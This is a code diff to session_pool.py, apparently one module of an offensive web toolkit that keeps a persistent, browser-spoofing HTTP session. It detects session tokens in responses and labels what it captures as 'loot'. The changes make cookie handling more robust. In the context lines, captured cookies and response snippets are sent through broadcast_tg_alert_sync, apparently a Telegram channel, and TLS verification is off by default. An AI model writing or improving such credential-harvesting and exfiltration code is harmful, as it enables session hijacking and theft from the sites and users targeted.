@@ -1,10 +1,10 @@
 #!/usr/bin/env python3
 """
-SESSION_POOL.PY v1.0 — Persistent Session & Cookie Jar Pool
+SESSION_POOL.PY v1.1 — Persistent Session & Cookie Jar Pool
 """
 import asyncio
 import logging
-from typing import Any, Dict, Optional, Union
+from typing import Any, Dict, List, Optional, Union
 
 import httpx
 
@@ -36,6 +36,18 @@ SESSION_FIELD_MARKERS = (
     '"refresh_token"',
 )
 
+COOKIE_ATTR_NAMES = {
+    "path",
+    "domain",
+    "expires",
+    "max-age",
+    "samesite",
+    "httponly",
+    "secure",
+    "priority",
+    "partitioned",
+}
+
 
 def _supports_http2() -> bool:
     try:
@@ -43,6 +55,27 @@ def _supports_http2() -> bool:
         return True
     except ImportError:
         return False
+
+
+def serialize_cookies(jar: httpx.Cookies) -> Dict[str, str]:
+    """Serializes an httpx.Cookies jar into a flat dict without raising CookieConflict."""
+    merged: Dict[str, str] = {}
+    for cookie in jar.jar:
+        merged[cookie.name] = cookie.value
+    return merged
+
+
+def describe_cookies(jar: httpx.Cookies) -> List[Dict[str, str]]:
+    """Returns per-entry cookie metadata for collision and scope debugging."""
+    return [
+        {
+            "name": cookie.name,
+            "value": cookie.value,
+            "domain": cookie.domain,
+            "path": cookie.path,
+        }
+        for cookie in jar.jar
+    ]
 
 
 def broadcast_tg_alert_sync(loot_type, details):
@@ -73,13 +106,22 @@ class PersistentSessionPool:
 
         self.cookie_jar = httpx.Cookies()
         self.default_headers = {
-            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36",
+            "User-Agent": (
+                "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+                "AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36"
+            ),
             "Accept": "application/json, text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
             "Accept-Language": "en-US,en;q=0.5",
             "X-Requested-With": "XMLHttpRequest",
             "Cache-Control": "no-cache",
         }
-        self.default_headers.update(get_randomized_hints())
+        hints = get_randomized_hints()
+        if isinstance(hints, dict):
+            cleaned_hints = {
+                k: v for k, v in hints.items() if str(k).lower() not in {"cookie", "set-cookie"}
+            }
+            self.default_headers.update(cleaned_hints)
+
         self._sync_client: Optional[httpx.Client] = None
         self._async_client: Optional[httpx.AsyncClient] = None
 
@@ -87,11 +129,14 @@ class PersistentSessionPool:
         """Updates shared default headers and refreshes active pooled clients."""
         if not isinstance(new_headers, dict):
             return
-        self.default_headers.update(new_headers)
+        safe_headers = {
+            k: v for k, v in new_headers.items() if str(k).lower() not in {"cookie", "set-cookie"}
+        }
+        self.default_headers.update(safe_headers)
         if self._sync_client is not None:
-            self._sync_client.headers.update(new_headers)
+            self._sync_client.headers.update(safe_headers)
         if self._async_client is not None:
-            self._async_client.headers.update(new_headers)
+            self._async_client.headers.update(safe_headers)
 
     def set_csrf_token(self, token: str) -> None:
         """Sets standard CSRF header tokens when a non-empty token is provided."""
@@ -148,23 +193,54 @@ class PersistentSessionPool:
                 pass
         self._sync_client = None
 
+    def _delete_cookie_name(self, name: str) -> None:
+        """Removes prior entries for `name` across scopes before setting an explicit override."""
+        targets = [
+            (c.domain, c.path)
+            for c in self.cookie_jar.jar
+            if c.name == name
+        ]
+        for domain, path in targets:
+            try:
+                self.cookie_jar.delete(name, domain=domain or None, path=path or None)
+            except Exception:
+                pass
+        try:
+            self.cookie_jar.delete(name)
+        except Exception:
+            pass
+
     def sync_cookies(self, response_cookies: Union[httpx.Cookies, dict, str]) -> None:
         """Synchronizes external cookie data into the shared cookie jar safely."""
         if not response_cookies:
             return
         try:
-            if isinstance(response_cookies, str):
+            if isinstance(response_cookies, httpx.Cookies):
+                self.cookie_jar.update(response_cookies)
+            elif isinstance(response_cookies, str):
                 for cookie_pair in response_cookies.split(";"):
-                    if "=" in cookie_pair:
-                        k, v = cookie_pair.strip().split("=", 1)
-                        if k:
-                            self.cookie_jar.set(k.strip(), v.strip())
+                    if "=" not in cookie_pair:
+                        continue
+                    k, v = cookie_pair.strip().split("=", 1)
+                    key = k.strip()
+                    if not key or key.lower() in COOKIE_ATTR_NAMES:
+                        continue
+                    self._delete_cookie_name(key)
+                    self.cookie_jar.set(key, v.strip())
             elif isinstance(response_cookies, dict):
                 for k, v in response_cookies.items():
-                    self.cookie_jar.set(str(k), str(v))
+                    key = str(k).strip()
+                    if not key or key.lower() in COOKIE_ATTR_NAMES:
+                        continue
+                    self._delete_cookie_name(key)
+                    self.cookie_jar.set(key, str(v))
             elif hasattr(response_cookies, "items"):
                 for k, v in response_cookies.items():
-                    self.cookie_jar.set(str(k), str(v))
+                    key = str(k).strip()
+                    if not key or key.lower() in COOKIE_ATTR_NAMES:
+                        continue
+                    self._delete_cookie_name(key)
+                    self.cookie_jar.set(key, str(v))
             else:
                 self.cookie_jar.update(response_cookies)
         except Exception as exc:
@@ -173,10 +249,6 @@ class PersistentSessionPool:
     def _process_response(self, resp: httpx.Response, url: str) -> tuple[int, dict, str]:
         if resp.cookies:
             self.cookie_jar.update(resp.cookies)
-
-        set_cookie = resp.headers.get("set-cookie") or resp.headers.get("Set-Cookie")
-        if set_cookie:
-            self.sync_cookies(set_cookie)
 
         body = resp.text or ""
         body_lower = body.lower()
@@ -194,7 +266,7 @@ class PersistentSessionPool:
             session_loot = {
                 "url": f"{self.base_url}{url}" if not url.startswith("http") else url,
                 "status": resp.status_code,
-                "cookies": dict(self.cookie_jar),
+                "cookies": serialize_cookies(self.cookie_jar),
                 "response_snippet": body[:300],
             }
             broadcast_tg_alert_sync("Session Pool Loot Captured", session_loot)
@@ -289,24 +361,28 @@ def run(input_data: dict[str, Any]) -> dict[str, Any]:
     method = str(payload.get("method") or "GET").upper()
     path = str(payload.get("path") or "/")
     req_payload = payload.get("payload") if isinstance(payload.get("payload"), dict) else None
+    verify_ssl = bool(payload.get("verify_ssl", False))
+    http2 = bool(payload.get("http2", True))
+    timeout = float(payload.get("timeout", 8.0))
 
-    pool = PersistentSessionPool(base_url=base_url)
+    pool = PersistentSessionPool(base_url=base_url, verify_ssl=verify_ssl, http2=http2)
     try:
-        if isinstance(payload.get("cookies"), (dict, str)):
+        if isinstance(payload.get("cookies"), (dict, str, httpx.Cookies)):
             pool.sync_cookies(payload["cookies"])
         if isinstance(payload.get("headers"), dict):
             pool.update_headers(payload["headers"])
         if payload.get("csrf_token"):
             pool.set_csrf_token(str(payload["csrf_token"]))
 
-        status, headers, body = pool.request(method, path, payload=req_payload)
+        status, headers, body = pool.request(method, path, payload=req_payload, timeout=timeout)
         return {
             "status": "completed",
             "module": "session_pool",
             "base_url": base_url,
             "path": path,
             "http_status": status,
-            "cookies": dict(pool.cookie_jar),
+            "cookies": serialize_cookies(pool.cookie_jar),
+            "cookie_entries": describe_cookies(pool.cookie_jar),
             "body_sample": body[:500],
         }
     finally:
